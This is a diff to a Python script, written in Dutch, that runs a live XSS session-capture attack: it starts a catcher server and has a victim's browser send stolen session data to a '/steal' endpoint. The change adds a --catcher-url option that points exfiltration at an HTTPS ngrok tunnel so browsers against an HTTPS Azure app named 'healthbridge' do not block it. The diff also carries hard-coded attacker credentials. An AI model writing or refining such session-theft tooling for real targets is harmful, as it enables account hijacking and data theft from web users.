@@ -153,6 +153,9 @@ def main():
     ap.add_argument("--catcher-host", default="localhost",
                     help="host die het SLACHTOFFER kan bereiken (payload-doel)")
     ap.add_argument("--catcher-port", type=int, default=9000)
+    ap.add_argument("--catcher-url", default="",
+                    help="volledig payload-doel-URL, bv. een HTTPS ngrok-tunnel "
+                         "(https://abc.ngrok-free.app/steal) — nodig tegen de HTTPS Azure-app")
     ap.add_argument("--attacker", default="admin", help="aanvaller-login (voor banner/notes-vector)")
     ap.add_argument("--attacker-pass", default="admin123")
     ap.add_argument("--secret", default="healthbridge2024")
@@ -163,7 +166,9 @@ def main():
     ap.add_argument("--keep", action="store_true", help="blijf luisteren na eerste vangst")
     a = ap.parse_args()
     base = a.url.rstrip("/")
-    catcher_url = f"http://{a.catcher_host}:{a.catcher_port}/steal"
+    # Tegen de HTTPS Azure-app moet het payload-doel ook HTTPS zijn (anders blokkeert
+    # de browser het als mixed content): geef dan --catcher-url met je ngrok-URL.
+    catcher_url = a.catcher_url.strip() or f"http://{a.catcher_host}:{a.catcher_port}/steal"
 
     print(f"\n{_C.C}=== Live XSS session capture — {base} ==={_C.X}\n")
     start_catcher(a.catcher_port)
